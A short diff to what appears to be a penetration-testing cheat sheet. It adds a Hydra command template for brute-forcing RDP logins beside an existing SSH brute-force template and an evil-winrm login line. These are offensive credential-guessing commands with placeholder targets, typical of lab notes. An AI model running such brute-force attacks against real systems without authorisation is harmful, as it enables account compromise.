@@ -41,9 +41,15 @@ evil-winrm -i <target-IP> -u <username> -p <password>
 
 ---
 
-## Using Hydra to Brute Force SSH
+## Using Hydra to RDP
+
+#### Using Hydra to Brute Force SSH
 
 ```bash
 hydra -L <USER LIST> -P <PASSWORD LIST> ssh://<TARGET IP>
 ```
 
+#### Using Hydra to RDP
+```bash
+hydra -L <USER LIST> -P <PASSWORD LIST> rdp://<TARGET IP>
+```
